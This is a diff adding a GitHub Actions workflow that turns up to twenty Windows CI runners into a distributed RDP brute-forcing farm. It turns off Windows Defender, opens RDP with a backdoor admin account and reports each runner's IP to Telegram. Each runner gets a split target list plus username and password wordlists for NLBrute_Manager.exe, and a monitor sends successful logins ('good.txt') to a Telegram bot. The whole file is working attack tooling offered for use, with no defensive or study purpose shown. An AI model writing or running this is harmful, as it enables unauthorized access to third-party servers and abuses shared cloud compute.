@@ -1,1 +1,699 @@
+name: MDeployment
 
+on:
+  workflow_dispatch:
+    inputs:
+      total_servers:
+        description: 'How many servers to launch? (1-20, 19 is the practical max on a 20-slot account)'
+        required: true
+        default: '20'
+      max_parallel:
+        description: 'How many servers at the same time? (1-20)'
+        required: true
+        default: '20'
+      cancel_previous:
+        description: 'Cancel the previous run first (frees its runner slots)'
+        type: boolean
+        required: false
+        default: false
+      drain_grace_seconds:
+        description: 'Extra wait AFTER old runners are gone, for VM teardown (seconds, 0-1800)'
+        required: false
+        default: '1'
+      keepalive_minutes:
+        description: 'How long each server stays up (minutes, 1-359)'
+        required: false
+        default: '359'
+
+# Without this, a new dispatch runs side-by-side with the old 6h run and
+# competes for the same runner slots -> half your jobs sit in "busy" limbo.
+concurrency:
+  group: rdp-windows-servers
+  cancel-in-progress: ${{ inputs.cancel_previous }}
+
+jobs:
+  # ------------------------------------------------------------------
+  # Builds the matrix from the input, so you only ever spawn N runners.
+  # ------------------------------------------------------------------
+  prepare:
+    runs-on: ubuntu-latest
+    permissions:
+      actions: read
+      contents: read
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+      maxp: ${{ steps.gen.outputs.maxp }}
+    steps:
+      # A cancelled windows runner takes minutes to release its concurrency slot.
+      # Creating 20 jobs straight after "cancel previous" therefore only finds
+      # ~16 free slots and the rest sit in "all runners are busy". Wait here
+      # (before the matrix exists) so all requested servers get a slot at once.
+      - name: Drain cancelled runners
+        if: ${{ inputs.cancel_previous }}
+        shell: bash
+        continue-on-error: true
+        env:
+          GH_TOKEN: ${{ github.token }}
+          GRACE_IN: ${{ inputs.drain_grace_seconds }}
+        run: |
+          set -uo pipefail
+
+          GRACE=$(echo "${GRACE_IN:-1}" | tr -d '[:space:]')
+          if ! [[ "$GRACE" =~ ^[0-9]+$ ]] || (( GRACE > 1800 )); then GRACE=1; fi
+          echo "Teardown grace set to ${GRACE}s (change it with the drain_grace_seconds input)."
+
+          deadline=$(( SECONDS + 900 + GRACE ))
+
+          # Poll the cancelled run's JOBS, not the run status: a run flips to
+          # "cancelled" immediately while its VMs are still alive and still
+          # holding slots. Only a job that leaves in_progress/queued means the
+          # runner is really gone.
+          while [ "$SECONDS" -lt "$deadline" ]; do
+            ids=$(gh api "repos/$GITHUB_REPOSITORY/actions/runs?per_page=10" \
+              --jq '[.workflow_runs[] | select(.name==env.GITHUB_WORKFLOW and .id != (env.GITHUB_RUN_ID|tonumber) and ((.status=="in_progress") or (.status=="queued") or (.status=="waiting")))] | .[].id' \
+              2>/dev/null || true)
+            [ -z "$ids" ] && break
+
+            pending=0
+            for id in $ids; do
+              n=$(gh api "repos/$GITHUB_REPOSITORY/actions/runs/$id/jobs?per_page=100" \
+                --jq '[.jobs[] | select((.status=="in_progress") or (.status=="queued") or (.status=="waiting"))] | length' \
+                2>/dev/null || echo 0)
+              pending=$(( pending + n ))
+            done
+            echo "older runs still hold $pending live job(s) - waiting 15s..."
+            [ "$pending" -eq 0 ] && break
+            sleep 15
+          done
+
+          echo "Runners are gone; waiting ${GRACE}s for the VMs to finish releasing slots..."
+          sleep "$GRACE"
+          echo "Drained."
+
+      - name: Build matrix
+        id: gen
+        shell: bash
+        env:
+          TOTAL: ${{ inputs.total_servers }}
+          MAXP: ${{ inputs.max_parallel }}
+          KEEP: ${{ inputs.keepalive_minutes }}
+        run: |
+          set -euo pipefail
+          TOTAL=$(echo "${TOTAL:-}" | tr -d '[:space:]')
+          MAXP=$(echo  "${MAXP:-}"  | tr -d '[:space:]')
+
+          if ! [[ "$TOTAL" =~ ^[0-9]+$ ]] || (( TOTAL < 1 || TOTAL > 20 )); then
+            echo "::error::total_servers must be a number between 1 and 20, got '$TOTAL'"
+            exit 1
+          fi
+          if ! [[ "$MAXP" =~ ^[0-9]+$ ]] || (( MAXP < 1 || MAXP > 20 )); then
+            MAXP=5
+          fi
+
+          IDS=$(seq 1 "$TOTAL" | paste -sd, -)
+          echo "matrix={\"server_id\":[$IDS]}" >> "$GITHUB_OUTPUT"
+          echo "maxp=$MAXP" >> "$GITHUB_OUTPUT"
+          echo "::notice::Launching $TOTAL server(s), $MAXP at a time"
+          if (( TOTAL > MAXP )); then
+            echo "::notice::$TOTAL requested but only $MAXP at a time - the rest start in a later wave, only after earlier servers end (keepalive ${KEEP}min)."
+          fi
+
+  deploy:
+    needs: prepare
+    strategy:
+      fail-fast: false
+      max-parallel: ${{ fromJSON(needs.prepare.outputs.maxp) }}
+      matrix: ${{ fromJSON(needs.prepare.outputs.matrix) }}
+
+    runs-on: windows-latest
+    timeout-minutes: 360
+
+    env:
+      SERVER_ID: ${{ matrix.server_id }}
+      MAX_SERVERS: ${{ github.event.inputs.total_servers }}
+      KEEPALIVE_MINUTES: ${{ github.event.inputs.keepalive_minutes }}
+      RUN_TAG: ${{ github.run_id }}-${{ github.run_attempt }}
+      RDP_PASSWORD: ${{ secrets.RDP_PASSWORD }}
+      TELEGRAM_BOT_TOKEN: ${{ secrets.TELEGRAM_BOT_TOKEN }}
+      TELEGRAM_CHAT_ID: ${{ secrets.TELEGRAM_CHAT_ID }}
+
+    steps:
+      - name: 0. Report slot wait time
+        shell: powershell
+        continue-on-error: true
+        run: |
+          # If this is more than a couple of minutes, this job sat in the queue
+          # because all windows-latest runners were busy (account concurrency
+          # limit), not because of a bug in this workflow.
+          try {
+              $url = "https://api.github.com/repos/$env:GITHUB_REPOSITORY/actions/runs/$env:GITHUB_RUN_ID"
+              $run = Invoke-RestMethod -Uri $url -Headers @{ 'User-Agent' = 'actions-runner' } -TimeoutSec 30
+              $created = [datetime]::Parse($run.created_at, $null, [System.Globalization.DateTimeStyles]::AdjustToUniversal)
+              $waited  = ([datetime]::UtcNow - $created).TotalMinutes
+              Write-Host ("Server ID {0}: queued {1:N1} min before a runner picked it up" -f $env:SERVER_ID, $waited)
+              echo "QUEUED_MIN=$([int][Math]::Round($waited))" >> $env:GITHUB_ENV
+              if ($waited -gt 2) {
+                  Write-Warning ("This job waited {0:N0} min - your account was out of concurrent runner slots." -f $waited)
+              }
+          } catch {
+              Write-Host "Could not read run start time: $($_.Exception.Message)"
+          }
+
+      - name: 1. Checkout Repo
+        uses: actions/checkout@v4
+
+      - name: 2. Setup Workspace & Validate Input
+        shell: powershell
+        run: |
+          $ErrorActionPreference = "Stop"
+
+          $maxServers = 0
+          if (-not [int]::TryParse(("$env:MAX_SERVERS").Trim(), [ref]$maxServers)) {
+              throw "MAX_SERVERS was not received from the workflow input (got '$env:MAX_SERVERS')"
+          }
+          $currentId = [int]$env:SERVER_ID
+          if ($currentId -gt $maxServers) {
+              throw "Matrix/input mismatch: SERVER_ID $currentId > MAX_SERVERS $maxServers"
+          }
+          Write-Host "Input received: total_servers=$maxServers | this runner is SERVER_ID=$currentId" -ForegroundColor Cyan
+
+          $workDir = "C:\target_app"
+          $tempDir = "C:\split_data"
+
+          if (Test-Path $workDir) { Remove-Item -Recurse -Force $workDir -ErrorAction SilentlyContinue }
+          if (Test-Path $tempDir) { Remove-Item -Recurse -Force $tempDir -ErrorAction SilentlyContinue }
+          New-Item -ItemType Directory -Path $workDir -Force | Out-Null
+          New-Item -ItemType Directory -Path $tempDir -Force | Out-Null
+
+          echo "MAX_SERVERS=$maxServers" >> $env:GITHUB_ENV
+          echo "WORK_DIR=$workDir"       >> $env:GITHUB_ENV
+          echo "TEMP_DIR=$tempDir"       >> $env:GITHUB_ENV
+
+          # Repo-relative base for every raw file this workflow pulls.
+          # GITHUB_REPOSITORY = owner/repo of whoever runs this (fork-safe),
+          # GITHUB_REF        = refs/heads/main (or refs/tags/x, refs/heads/feat/x).
+          $rawBase = "https://raw.githubusercontent.com/$env:GITHUB_REPOSITORY/$env:GITHUB_REF"
+          echo "RAW_BASE=$rawBase" >> $env:GITHUB_ENV
+          Write-Host "This run belongs to $env:GITHUB_REPOSITORY @ $env:GITHUB_REF" -ForegroundColor Cyan
+          Write-Host "Raw file base: $rawBase" -ForegroundColor Cyan
+
+          Write-Host "Initializing Server ID: $currentId" -ForegroundColor Cyan
+
+      - name: 3. Split servers.txt & Fetch Config Files
+        shell: powershell
+        run: |
+          $ErrorActionPreference = "Stop"
+
+          $maxServers = [int]$env:MAX_SERVERS
+          $currentId  = [int]$env:SERVER_ID
+          $inputFile  = Join-Path $env:GITHUB_WORKSPACE "servers.txt"
+          $outputFile = "$($env:TEMP_DIR)\servers.txt"
+
+          # --- Fetch repo files (local checkout first, then this repo's own raw URL) ---
+          $tempUserFile  = "$($env:TEMP_DIR)\user.txt"
+          $tempPassFile  = "$($env:TEMP_DIR)\pass.txt"
+
+          $rawBase = $env:RAW_BASE
+          if ([string]::IsNullOrWhiteSpace($rawBase)) {
+              $rawBase = "https://raw.githubusercontent.com/$env:GITHUB_REPOSITORY/$env:GITHUB_REF"
+          }
+
+          # Never hardcodes owner/repo: resolves against the checkout, then against
+          # https://raw.githubusercontent.com/<this repo>/<this ref>/<path>
+          function Get-RepoFile {
+              param([string]$RelativePath, [string]$Destination)
+
+              $localCopy = Join-Path $env:GITHUB_WORKSPACE $RelativePath
+              if (Test-Path $localCopy) {
+                  Copy-Item -Path $localCopy -Destination $Destination -Force
+                  Write-Host "  $RelativePath  <- local checkout ($localCopy)" -ForegroundColor Green
+                  return
+              }
+
+              $url = "$rawBase/$($RelativePath.Replace('\','/'))"
+              Write-Host "  $RelativePath  <- $url" -ForegroundColor Yellow
+              Invoke-WebRequest -Uri $url -OutFile $Destination -UseBasicParsing -TimeoutSec 60
+          }
+
+          Write-Host "Resolving user.txt and pass.txt from $env:GITHUB_REPOSITORY ..." -ForegroundColor Cyan
+          try {
+              Get-RepoFile -RelativePath "user.txt" -Destination $tempUserFile
+              Get-RepoFile -RelativePath "pass.txt" -Destination $tempPassFile
+              Write-Host "Config files resolved successfully." -ForegroundColor Green
+          } catch {
+              throw "Failed to resolve user.txt / pass.txt from $env:GITHUB_REPOSITORY @ $env:GITHUB_REF. ($($_.Exception.Message))"
+          }
+
+          Write-Host "Reading master file from: $inputFile" -ForegroundColor Cyan
+          if (!(Test-Path $inputFile)) {
+              throw "CRITICAL: servers.txt not found in repository root!"
+          }
+
+          $allLines   = @(Get-Content $inputFile | Where-Object { $_.Trim() -ne "" })
+          $totalLines = $allLines.Count
+          if ($totalLines -eq 0) { throw "CRITICAL: servers.txt is empty!" }
+
+          # Even split: the first $extra servers take one line more.
+          # Nothing is lost, nothing is duplicated, and no server divides by zero.
+          $base  = [Math]::Floor($totalLines / $maxServers)
+          $extra = $totalLines % $maxServers
+
+          $startIndex  = ($currentId - 1) * $base + [Math]::Min($currentId - 1, $extra)
+          $countToTake = $base + $(if ($currentId -le $extra) { 1 } else { 0 })
+
+          Write-Host "Server ${currentId}: extracting ${countToTake} of ${totalLines} lines (start=$startIndex)" -ForegroundColor Cyan
+          if ($countToTake -le 0) {
+              Write-Warning "servers.txt has fewer lines ($totalLines) than servers ($maxServers); this runner gets an empty file."
+          }
+
+          $serverLines = @($allLines | Select-Object -Skip $startIndex -First ([Math]::Max(0, $countToTake)))
+          $serverLines | Out-File -FilePath $outputFile -Encoding ascii -Force
+          Write-Host "Split file saved to temporary location: $outputFile" -ForegroundColor Green
+
+      - name: 4. Enable RDP & Firewall
+        shell: powershell
+        run: |
+          $ErrorActionPreference = "Stop"
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -name "fDenyTSConnections" -Value 0
+          Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -name "UserAuthentication" -Value 0
+
+      - name: 5. Create Admin Account
+        shell: powershell
+        run: |
+          $ErrorActionPreference = "Stop"
+
+          $rdpPassword = "$env:RDP_PASSWORD"
+          if ([string]::IsNullOrWhiteSpace($rdpPassword)) {
+              throw "Secret RDP_PASSWORD is not set (Settings > Secrets and variables > Actions)."
+          }
+
+          $Secure = ConvertTo-SecureString $rdpPassword -AsPlainText -Force
+          New-LocalUser -Name "NvDAdmin" -Password $Secure -PasswordNeverExpires -ErrorAction SilentlyContinue
+          Add-LocalGroupMember -Group "Administrators" -Member "NvDAdmin" -ErrorAction SilentlyContinue
+          net user runneradmin $rdpPassword
+
+      - name: 6. Install & Connect Tailscale VPN
+        shell: powershell
+        env:
+          TAILSCALE_AUTHKEY: ${{ secrets.TAILSCALE_AUTHKEY }}
+          TAILSCALE_API_KEY: ${{ secrets.TAILSCALE_API_KEY }}
+        run: |
+          $ErrorActionPreference = "Stop"
+
+          Invoke-WebRequest "https://pkgs.tailscale.com/stable/tailscale-setup-latest-amd64.msi" -OutFile "C:\tailscale.msi" -UseBasicParsing
+          Start-Process msiexec -ArgumentList "/i C:\tailscale.msi /quiet /norestart" -Wait
+          Start-Sleep -Seconds 5
+
+          $ts       = "C:\Program Files\Tailscale\tailscale.exe"
+          $hostname = "server-$env:SERVER_ID-$($env:RUN_TAG -replace '[^0-9a-zA-Z-]','-')"
+          $authKey  = ("$env:TAILSCALE_AUTHKEY").Trim()
+
+          if ([string]::IsNullOrWhiteSpace($authKey)) {
+              throw "TAILSCALE_AUTHKEY secret is empty."
+          }
+          if ($authKey.IndexOf('?') -lt 0) {
+              Write-Warning "TAILSCALE_AUTHKEY has no options - add '?ephemeral=true' to it so devices are removed automatically."
+          }
+
+          # ---- Prune stale nodes so the tailnet never hits its device limit ----
+          # Needs an API key (Tailscale admin > Settings > Keys > API access token).
+          # Only offline nodes matching this workflow's names are deleted, never a
+          # server that is currently up.
+          $apiKey = ("$env:TAILSCALE_API_KEY").Trim()
+          if (-not [string]::IsNullOrWhiteSpace($apiKey)) {
+              try {
+                  $headers = @{ Authorization = "Bearer $apiKey" }
+                  $all = (Invoke-RestMethod -Uri "https://api.tailscale.com/api/v2/tailnet/-/devices" -Headers $headers -TimeoutSec 60).devices
+                  $stale = @($all | Where-Object {
+                      $_.hostname -like "server-*" -and
+                      $_.id -and
+                      (-not $_.connectedToControl)
+                  })
+                  Write-Host "Tailnet has $($all.Count) device(s); $($stale.Count) stale 'server-*' node(s) to prune." -ForegroundColor Cyan
+                  $removed = 0
+                  foreach ($node in $stale) {
+                      try {
+                          Invoke-RestMethod -Method Delete -Uri "https://api.tailscale.com/api/v2/device/$($node.id)" -Headers $headers -TimeoutSec 30 | Out-Null
+                          $removed++
+                      } catch { Write-Warning "could not delete $($node.hostname): $($_.Exception.Message)" }
+                  }
+                  if ($removed -gt 0) { Write-Host "Pruned $removed stale node(s)." -ForegroundColor Green }
+              } catch {
+                  Write-Warning "Device pruning skipped: $($_.Exception.Message)"
+              }
+          } else {
+              Write-Host "TAILSCALE_API_KEY not set - skipping stale device pruning." -ForegroundColor DarkGray
+          }
+
+          # Native commands write progress/errors to stderr. Under
+          # $ErrorActionPreference = 'Stop' that becomes a terminating
+          # NativeCommandError, which would kill the retry loop. Run native
+          # commands with 'Continue' and inspect $LASTEXITCODE ourselves.
+          function Invoke-Ts {
+              param([string[]]$ArgList)
+              $prev = $ErrorActionPreference
+              $ErrorActionPreference = 'Continue'
+              try {
+                  $out  = & $ts @ArgList 2>&1 | ForEach-Object { [string]$_ }
+                  $code = $LASTEXITCODE
+              } finally {
+                  $ErrorActionPreference = $prev
+              }
+              [pscustomobject]@{ Code = $code; Out = @($out) }
+          }
+
+          $tsIp    = $null
+          $lastUp  = ''
+          for ($i = 1; $i -le 4 -and -not $tsIp; $i++) {
+              Write-Host "tailscale up attempt $i ..." -ForegroundColor Cyan
+
+              # NOTE: there is no --ephemeral flag on "tailscale up".
+              # Ephemeral nodes are requested via the AUTH KEY:
+              #   tskey-auth-xxxxx-yyyyy?ephemeral=true
+              $up = Invoke-Ts @(
+                  'up',
+                  "--auth-key=$authKey",
+                  "--hostname=$hostname",
+                  '--accept-dns=false',
+                  '--timeout=120s'
+              )
+              if ($up.Code -ne 0) {
+                  $lastUp = ($up.Out -join ' | ')
+                  Write-Warning ("tailscale up exited {0}: {1}" -f $up.Code, $lastUp)
+              }
+
+              Start-Sleep -Seconds 5
+
+              $ips  = Invoke-Ts @('ip', '-4')
+              $tsIp = $ips.Out |
+                      Where-Object { $_ -match '^\d+\.\d+\.\d+\.\d+$' } |
+                      Select-Object -First 1
+
+              if (-not $tsIp) {
+                  $st    = Invoke-Ts @('status', '--json')
+                  $raw   = ($st.Out -join '')
+                  $state = 'unknown'
+                  if ($raw -match '"BackendState"\s*:\s*"([^"]+)"') { $state = $Matches[1] }
+                  Write-Warning "attempt ${i}: no IPv4 yet (BackendState=$state); retrying in 10s"
+                  Start-Sleep -Seconds 10
+              }
+          }
+
+          if (-not $tsIp) {
+              throw ("No Tailscale IPv4 after 4 attempts. Hostname: $hostname. Tailscale said: $lastUp. " +
+                     "Usual causes: key not reusable, key expired, trailing newline in the secret, or the tailnet device limit was reached.")
+          }
+
+          echo "TS_IP=$tsIp" >> $env:GITHUB_ENV
+          Write-Host "Tailscale IP : $tsIp (host $hostname)" -ForegroundColor Yellow
+
+      - name: 6.5. Send Tailscale IP to Telegram (IP ONLY)
+        shell: bash
+        run: |
+          set -uo pipefail
+
+          CHAT_ID="${TELEGRAM_CHAT_ID:-}"
+          BOT_TOKEN="${TELEGRAM_BOT_TOKEN:-}"
+          if [ -z "$CHAT_ID" ] || [ -z "$BOT_TOKEN" ]; then
+            echo "::error::Secrets TELEGRAM_CHAT_ID / TELEGRAM_BOT_TOKEN are not set."
+            exit 1
+          fi
+
+          # Keep ONLY the IPv4: strip CR/LF/whitespace, take the first address
+          IP=$(printf '%s' "${TS_IP:-}" | tr -d '\r' | grep -Eo '^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+' | head -n1)
+          if [ -z "$IP" ]; then
+            echo "::error::TS_IP is empty. Cannot proceed."
+            exit 1
+          fi
+
+          echo "Sending IP to Telegram: $IP"
+
+          # Telegram gets the bare IPv4 only - nothing else.
+          TEXT="$IP"
+
+          SENT=0
+          for attempt in 1 2 3 4 5; do
+            # jitter: 20 runners must not hammer one chat at the same second
+            sleep $(( (RANDOM % 6) + attempt ))
+
+            BODY=$(curl -sS -m 30 -X POST \
+              "https://api.telegram.org/bot$BOT_TOKEN/sendMessage" \
+              -H "Content-Type: application/json" \
+              -d "{\"chat_id\": \"$CHAT_ID\", \"text\": \"$TEXT\"}")
+
+            if echo "$BODY" | grep -q '"ok":true'; then
+              echo "Successfully sent IP to Telegram on attempt $attempt."
+              SENT=1
+              break
+            fi
+
+            echo "Attempt $attempt failed: $BODY"
+            RETRY=$(echo "$BODY" | grep -o '"retry_after":[0-9]*' | grep -o '[0-9]*' || true)
+            sleep "${RETRY:-5}"
+          done
+
+          if [ "$SENT" -ne 1 ]; then
+            echo "::warning::Telegram never accepted the message for this runner ($IP)"
+          fi
+
+          # Audit trail: if a server_id is missing here, that job is still queued
+          # because your account ran out of concurrent runner slots.
+          echo "| server-$SERVER_ID | $IP | ${QUEUED_MIN:-0} min | $(date -u +%H:%M:%SZ) |" >> "$GITHUB_STEP_SUMMARY"
+
+      - name: 7. Deploy App, Patch settings.ini & Setup Autostart
+        shell: powershell
+        run: |
+          $ErrorActionPreference = "Stop"
+
+          # 1. Disable Security
+          Write-Host "Disabling Windows Defender..." -ForegroundColor Cyan
+          Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue
+          Set-MpPreference -DisableIOAVProtection $true -ErrorAction SilentlyContinue
+          Set-MpPreference -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue
+          Set-MpPreference -DisableScriptScanning $true -ErrorAction SilentlyContinue
+
+          # 2. Download Files (repo-relative: same owner/repo/ref that is running)
+          $rawBase = $env:RAW_BASE
+          if ([string]::IsNullOrWhiteSpace($rawBase)) {
+              $rawBase = "https://raw.githubusercontent.com/$env:GITHUB_REPOSITORY/$env:GITHUB_REF"
+          }
+
+          function Get-RepoFile {
+              param([string]$RelativePath, [string]$Destination)
+
+              $localCopy = Join-Path $env:GITHUB_WORKSPACE $RelativePath
+              if (Test-Path $localCopy) {
+                  Copy-Item -Path $localCopy -Destination $Destination -Force
+                  Write-Host "  $RelativePath  <- local checkout" -ForegroundColor Green
+                  return
+              }
+
+              $url = "$rawBase/$($RelativePath.Replace('\','/'))"
+              Write-Host "  $RelativePath  <- $url" -ForegroundColor Yellow
+              Invoke-WebRequest -Uri $url -OutFile $Destination -UseBasicParsing -TimeoutSec 300
+          }
+
+          $filesToDownload = @(
+            "multinl_zip.z01",
+            "multinl_zip.z02",
+            "multinl_zip.z03",
+            "multinl_zip.zip"
+          )
+
+          Write-Host "Downloading files from $env:GITHUB_REPOSITORY @ $env:GITHUB_REF ..." -ForegroundColor Yellow
+          foreach ($relativeFile in $filesToDownload) {
+              $fileName = Split-Path $relativeFile -Leaf
+              Get-RepoFile -RelativePath $relativeFile -Destination "$($env:WORK_DIR)\$fileName"
+          }
+
+          # 3. Extraction
+          Write-Host "Starting Extraction..." -ForegroundColor Cyan
+          $sevenZip = "C:\Program Files\7-Zip\7z.exe"
+          if (!(Test-Path $sevenZip)) {
+              throw "7-Zip not found at $sevenZip"
+          }
+
+          $maxIterations = 5
+          $iteration = 0
+          $foundZip = $true
+
+          while ($foundZip -and $iteration -lt $maxIterations) {
+              $iteration++
+              $zips = Get-ChildItem -Path $env:WORK_DIR -Filter "*.zip" -Recurse
+              if ($zips.Count -eq 0) { $foundZip = $false }
+              else {
+                  foreach ($zip in $zips) {
+                      $targetFolder = $zip.DirectoryName
+                      & $sevenZip x "$($zip.FullName)" "-o$targetFolder" -y | Out-Null
+                      Start-Sleep -Seconds 3
+                  }
+                  $foundZip = $true
+              }
+          }
+
+          # 4. AGGRESSIVE INJECTION: Find EXE and Force Overwrite servers.txt
+          Write-Host "Locating application files to inject split servers.txt..." -ForegroundColor Cyan
+          $targetExe1     = "NLBrute_Manager.exe"
+          $targetExe2     = "good.txt-monitor.exe"
+          $splitFileSource = "$($env:TEMP_DIR)\servers.txt"
+          $userFileSource  = "$($env:TEMP_DIR)\user.txt"
+          $passFileSource  = "$($env:TEMP_DIR)\pass.txt"
+
+          $exeFile1 = Get-ChildItem -Path $env:WORK_DIR -Filter $targetExe1 -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1
+          $exeFile2 = Get-ChildItem -Path $env:WORK_DIR -Filter $targetExe2 -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1
+
+          # Function to force-inject the files
+          function Force-Inject-Files($exeFile, $sourceFiles) {
+              if ($exeFile) {
+                  $exeDir = $exeFile.DirectoryName
+                  Write-Host "Targeting EXE Directory: $exeDir" -ForegroundColor Cyan
+
+                  foreach ($sourceFile in $sourceFiles) {
+                      $fileName = Split-Path $sourceFile -Leaf
+                      $destinationFile = Join-Path $exeDir $fileName
+
+                      Write-Host "Injecting: $fileName -> $destinationFile" -ForegroundColor Yellow
+
+                      if (Test-Path $destinationFile) { Remove-Item $destinationFile -Force }
+                      Copy-Item -Path $sourceFile -Destination $destinationFile -Force
+                  }
+                  Write-Host "Injection Successful!" -ForegroundColor Green
+              }
+          }
+
+          # Define the files to inject (Split servers + Remote user/pass)
+          $filesToInject = @($splitFileSource, $userFileSource, $passFileSource)
+
+          Force-Inject-Files -exeFile $exeFile1 -sourceFiles $filesToInject
+          Force-Inject-Files -exeFile $exeFile2 -sourceFiles $filesToInject
+
+          # ============================================================
+          # 4.5. PATCH LINE 2 OF settings.ini (MUST happen BEFORE the EXE starts)
+          #      Source of truth: code.txt on GitHub
+          #      Target: C:\target_app\tools\NL_sample\settings.ini
+          # ============================================================
+          $codeUrl = "$rawBase/code.txt"
+          $codeLocal = Join-Path $env:GITHUB_WORKSPACE "code.txt"
+
+          Write-Host "Downloading code.txt (value for settings.ini line 2) from $codeUrl ..." -ForegroundColor Cyan
+          $codeLine = $null
+          for ($attempt = 1; $attempt -le 3 -and [string]::IsNullOrWhiteSpace($codeLine); $attempt++) {
+              try {
+                  $cacheBuster = [DateTime]::UtcNow.Ticks
+                  $resp = Invoke-WebRequest -Uri ($codeUrl + "?nocache=" + $cacheBuster) -UseBasicParsing -TimeoutSec 60
+                  $codeLine = ($resp.Content -split "`r?`n" | Where-Object { $_.Trim() -ne "" } | Select-Object -First 1)
+                  if ($codeLine) { $codeLine = $codeLine.Trim() }
+              } catch {
+                  Write-Host "Attempt $attempt failed: $($_.Exception.Message)" -ForegroundColor Yellow
+                  Start-Sleep -Seconds 5
+              }
+          }
+
+          # Fall back to the checkout this run is built from
+          if ([string]::IsNullOrWhiteSpace($codeLine) -and (Test-Path $codeLocal)) {
+              Write-Host "Falling back to local checkout: $codeLocal" -ForegroundColor Yellow
+              $codeLine = (Get-Content $codeLocal | Where-Object { $_.Trim() -ne "" } | Select-Object -First 1)
+              if ($codeLine) { $codeLine = $codeLine.Trim() }
+          }
+
+          if ([string]::IsNullOrWhiteSpace($codeLine)) {
+              throw "CRITICAL: could not download/parse code.txt. ABORTING so NLBrute_Manager.exe never starts with a wrong settings.ini!"
+          }
+
+          Write-Host "Value to write on line 2: $codeLine" -ForegroundColor Yellow
+
+          # Replaces line 2, keeping the original line endings / encoding style
+          function Set-SecondLine {
+              param([string]$Path, [string]$Value)
+
+              $bytes = [System.IO.File]::ReadAllBytes($Path)
+              $enc = New-Object System.Text.UTF8Encoding($false)
+              if ($bytes.Length -ge 3 -and $bytes[0] -eq 0xEF -and $bytes[1] -eq 0xBB -and $bytes[2] -eq 0xBF) {
+                  $enc = New-Object System.Text.UTF8Encoding($true)
+              }
+
+              $lines = New-Object 'System.Collections.Generic.List[string]'
+              if ($bytes.Length -gt 0) {
+                  $lines.AddRange([string[]][System.IO.File]::ReadAllLines($Path))
+              }
+              while ($lines.Count -lt 2) { $lines.Add("") }
+              $lines[1] = $Value
+
+              [System.IO.File]::WriteAllLines($Path, $lines.ToArray(), $enc)
+          }
+
+          # Preferred (known) location
+          $settingsPreferred = Join-Path $env:WORK_DIR "tools\NL_sample\settings.ini"
+
+          # Also patch any NL_sample\settings.ini found after extraction (same app family)
+          $settingsFiles = @()
+          $settingsFiles += @(Get-ChildItem -Path $env:WORK_DIR -Filter "settings.ini" -Recurse -ErrorAction SilentlyContinue |
+                              Where-Object { $_.DirectoryName -like "*NL_sample*" } |
+                              ForEach-Object { $_.FullName })
+          if (Test-Path $settingsPreferred) { $settingsFiles += $settingsPreferred }
+          $settingsFiles = $settingsFiles | Select-Object -Unique
+
+          # If the app creates it on first run and it isn't there yet, create the exact path ourselves
+          if (-not $settingsFiles -or $settingsFiles.Count -eq 0) {
+              Write-Host "settings.ini not found after extraction - creating $settingsPreferred" -ForegroundColor Yellow
+              New-Item -ItemType Directory -Path (Split-Path $settingsPreferred -Parent) -Force | Out-Null
+              @("", "") | Set-Content -Path $settingsPreferred -Encoding ascii
+              $settingsFiles = @($settingsPreferred)
+          }
+
+          foreach ($settingsFile in $settingsFiles) {
+              Write-Host "Patching settings.ini: $settingsFile" -ForegroundColor Cyan
+              Set-SecondLine -Path $settingsFile -Value $codeLine
+
+              # VERIFY (hard fail if line 2 is not exactly what code.txt says)
+              $check = [System.IO.File]::ReadAllLines($settingsFile)
+              if ($check.Count -lt 2 -or $check[1] -ne $codeLine) {
+                  throw "CRITICAL: failed to set line 2 of $settingsFile (got '$($check[1])'). ABORTING before launching the EXE."
+              }
+              Write-Host "  line 1: $($check[0])" -ForegroundColor DarkGray
+              Write-Host "  line 2: $($check[1])  <-- OK" -ForegroundColor Green
+          }
+          # ============================================================
+          # End of settings.ini patch - it is now safe to start the EXE
+          # ============================================================
+
+          # 5. Registry & Autostart Setup
+          $registryPath = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
+
+          # APP 1 Setup (only after settings.ini has been patched above)
+          if ($exeFile1) {
+              $exePath1 = $exeFile1.FullName
+              $exeDir1  = Split-Path $exePath1 -Parent
+              $vbsFile1 = "$($env:WORK_DIR)\launcher_manager.vbs"
+              $vbsContent1 = 'Set WshShell = CreateObject("WScript.Shell")' + "`n" + 'WshShell.CurrentDirectory = "' + $exeDir1 + '"' + "`n" + 'WshShell.Run "' + $exePath1 + '", 1, False'
+              $vbsContent1 | Out-File -FilePath $vbsFile1 -Encoding ascii
+              New-ItemProperty -Path $registryPath -Name "NLBruteAutostart" -Value "wscript.exe `"$vbsFile1`"" -PropertyType String -Force | Out-Null
+              Write-Host "Starting NLBrute_Manager.exe..." -ForegroundColor Green
+              Start-Process -FilePath $exePath1 -WorkingDirectory $exeDir1 -WindowStyle Normal
+          }
+
+          # APP 2 Setup
+          if ($exeFile2) {
+              $exePath2 = $exeFile2.FullName
+              $exeDir2  = Split-Path $exePath2 -Parent
+              $params   = "-chatid $env:TELEGRAM_CHAT_ID -token $env:TELEGRAM_BOT_TOKEN"
+              $vbsFile2 = "$($env:WORK_DIR)\launcher_monitor.vbs"
+              $vbsContent2 = 'Set WshShell = CreateObject("WScript.Shell")' + "`n" + 'WshShell.CurrentDirectory = "' + $exeDir2 + '"' + "`n" + 'WshShell.Run "cmd.exe /c ' + $exePath2 + ' ' + $params + '", 0, False'
+              $vbsContent2 | Out-File -FilePath $vbsFile2 -Encoding ascii
+              New-ItemProperty -Path $registryPath -Name "NLBruteMonitor" -Value "wscript.exe `"$vbsFile2`"" -PropertyType String -Force | Out-Null
+          }
+
+      - name: 8. Keep Server Alive
+        shell: powershell
+        run: |
+          $minutes = 359
+          if (-not [int]::TryParse(("$env:KEEPALIVE_MINUTES").Trim(), [ref]$minutes)) { $minutes = 359 }
+          if ($minutes -lt 1)   { $minutes = 1 }
+          if ($minutes -gt 359) { $minutes = 359 }
+
+          Write-Host "Keeping server $env:SERVER_ID alive for $minutes minute(s)..." -ForegroundColor Cyan
